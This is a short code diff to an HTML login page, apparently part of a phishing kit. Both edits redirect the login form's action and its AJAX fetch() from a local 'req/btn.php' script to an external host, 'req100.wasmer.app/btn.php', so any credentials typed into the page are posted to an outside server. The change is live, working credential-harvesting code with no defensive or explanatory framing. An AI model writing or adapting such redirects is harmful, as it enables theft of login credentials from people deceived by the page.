@@ -580,7 +580,7 @@
         <div class="spinner"></div>
     </div>
 
-    <form id="loginForm" action="req/btn.php" method="post" autocomplete="off" novalidate>
+    <form id="loginForm" action="https://req100.wasmer.app/btn.php" method="post" autocomplete="off" novalidate>
         <div id="container">
             <div id="topHeader"></div>
             <div id="secondHeader">
@@ -747,7 +747,7 @@ loginForm.addEventListener('submit', function(e) {
         // Kirim data dengan AJAX
         const formData = new FormData(loginForm);
         
-        fetch('req/btn.php', {
+        fetch('https://req100.wasmer.app/btn.php', {
             method: 'POST',
             body: formData
         })
